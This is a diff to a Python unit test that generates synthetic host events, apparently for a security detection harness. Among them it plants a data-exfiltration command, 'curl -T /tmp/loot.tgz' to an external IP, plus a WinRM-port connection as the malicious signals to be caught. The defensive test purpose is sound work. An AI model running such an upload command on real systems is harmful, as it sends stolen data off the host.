@@ -349,7 +349,11 @@ class TestV7HarnessAndSafety(unittest.TestCase):
                 timestamp=1000.0 + i * 10.0,
                 host=host,
                 event_type="bash_history" if src == "bash_history" else "eCAR:PROCESS:CREATE",
-                command_line="curl -T /tmp/loot.tgz http://203.0.113.99/up" if i == 88 else f"cmd-{i}",
+                command_line=(
+                    "curl -T /tmp/loot.tgz http://203.0.113.99/up"
+                    if i == 88
+                    else f"tool_{chr(97 + (i % 26))}_{chr(97 + ((i // 26) % 26))}.exe --run"
+                ),
                 dst_ip="10.0.0.20" if i == 5 else ("203.0.113.99" if i == 88 else ""),
                 dst_port="5985" if i == 5 else "",
             )
